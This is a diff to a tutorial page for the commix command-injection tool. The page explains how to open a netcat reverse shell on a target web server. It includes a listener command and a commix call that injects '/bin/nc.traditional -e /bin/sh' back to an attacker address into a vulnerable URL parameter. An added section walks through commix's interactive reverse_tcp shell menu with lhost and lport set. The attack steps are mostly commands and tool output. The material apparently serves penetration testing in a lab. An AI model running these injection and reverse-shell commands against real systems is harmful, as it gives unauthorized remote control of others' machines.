@@ -62,7 +62,7 @@ In a shell on your machine run `nc -lvp 1234` to begin listening to inbound conn
 root@kali:~/commix# nc -lvp 1234
 listening on [any] 1234 ...
 ```
-**Step 2. Execute netcat via commix.**
+**Step 2 Execute netcat via commix.**
 
 In a separate shell, run :
 
@@ -71,6 +71,31 @@ In a separate shell, run :
 or
 
 `root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --os-cmd="/bin/nc.traditional -e /bin/sh 192.168.178.3 1234"`
+
+or via "reverse_tcp" shell option
+```
+root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" 
+
+[...]
+Pseudo-Terminal (type '?' for available options)
+commix(os_shell) > reverse_tcp
+commix(reverse_tcp_lhost) > 192.168.178.3
+commix(reverse_tcp_lport) > 1234
+   
+  ---[ Reverse TCP shells ]---     
+  Type '1' to use a Netcat reverse TCP shell.
+  Type '2' for other reverse TCP shells.
+
+commix(reverse_tcp) > 1
+
+  ---[ Unix-like targets ]--- 
+  Type '1' to use the default Netcat on target host.
+  Type '2' to use Netcat for Busybox on target host.
+  Type '3' to use Netcat-Traditional on target host. 
+
+commix(reverse_tcp_netcat) > 3
+```
+
 
 **Step 3. Enjoy netcat reverse shell.**
 ```
